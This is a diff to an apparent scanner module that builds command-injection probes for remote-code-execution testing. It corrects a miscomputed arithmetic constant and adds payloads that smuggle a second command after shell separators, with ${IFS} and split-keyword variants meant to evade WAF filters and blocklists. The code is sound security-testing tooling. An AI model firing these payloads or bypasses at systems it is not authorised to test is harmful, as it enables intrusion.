@@ -7,7 +7,7 @@ like "root" in the body, it proves the SHELL executed our command:
 
     command-exec   -- a command-substitution arithmetic ($((1337*31337)),
                       `set /a`, `expr`) wrapped in a unique marker makes the
-                      COMPUTED product 41896369 appear inside the marker. The
+                      COMPUTED product 41897569 appear inside the marker. The
                       payload carries only the operands, never the product, so
                       the product's presence proves shell evaluation.
 
@@ -54,11 +54,11 @@ class RCETechnique(str, Enum):
 
 # Unique marker + operands. 1337*31337 = 41897569 — an 8-digit product that is
 # uncommon and does NOT contain either operand as a substring, so stripping the
-# echoed operands cannot hide it. The marker makes an accidental "41896369" on
+# echoed operands cannot hide it. The marker makes an accidental "41897569" on
 # the page unable to satisfy the wrapped form.
 _MARK = "RCEz"
 _A, _B = 1337, 31337
-_RESULT = str(_A * _B)          # "41896369"
+_RESULT = str(_A * _B)          # "41897569"
 _MARKED_RESULT = f"{_MARK}{_RESULT}{_MARK}"
 
 # `id` output shape: uid=0(root) gid=0(root). Specific enough that it cannot be
@@ -79,14 +79,32 @@ class RCEFinding:
 # --------------------------------------------------------------------------- #
 
 def command_exec_payloads(original_value: str = "") -> List[str]:
-    """Separator-prefixed commands that echo a marker-wrapped computed product."""
+    """Separator-prefixed commands that echo a marker-wrapped computed product.
+
+    Three families of variants, so a single filter class cannot drop them all:
+
+      canonical      -- plain `echo RCEz$((A*B))RCEz`
+      ${IFS}-spaced  -- same, but every space replaced by ``${IFS}`` so a
+                        space-blocking WAF still lets it through (rce.md
+                        "Space bypasses")
+      echo-split     -- ``e""cho`` / ``e\\c\\h\\o`` splitting the keyword to
+                        bypass simple ``echo``/``exec`` blocklists (rce.md
+                        "Command obfuscation")
+    """
     ov = original_value
-    unix_echo = f"echo {_MARK}$(({_A}*{_B})){_MARK}"      # RCEz41896369RCEz
+    unix_echo = f"echo {_MARK}$(({_A}*{_B})){_MARK}"              # RCEz41897569RCEz
+    ifs_echo = f"echo${{IFS}}{_MARK}$(({_A}*{_B})){_MARK}"
+    split_echo = f'e""cho {_MARK}$(({_A}*{_B})){_MARK}'
+    esc_echo = f"e\\c\\h\\o {_MARK}$(({_A}*{_B})){_MARK}"
     payloads: List[str] = []
     for sep in (";", "|", "||", "&&", "\n", "%0a"):
         payloads.append(f"{ov}{sep}{unix_echo}")
+        payloads.append(f"{ov}{sep}{ifs_echo}")
     payloads.append(f"`{unix_echo}`")
     payloads.append(f"$({unix_echo})")
+    payloads.append(f"$({ifs_echo})")
+    payloads.append(f"{ov};{split_echo}")
+    payloads.append(f"{ov};{esc_echo}")
     # Windows cmd: `set /a` evaluates arithmetic (no marker, product-gated).
     payloads.append(f"{ov}& set /a {_A}*{_B}")
     payloads.append(f"{ov}| set /a {_A}*{_B}")
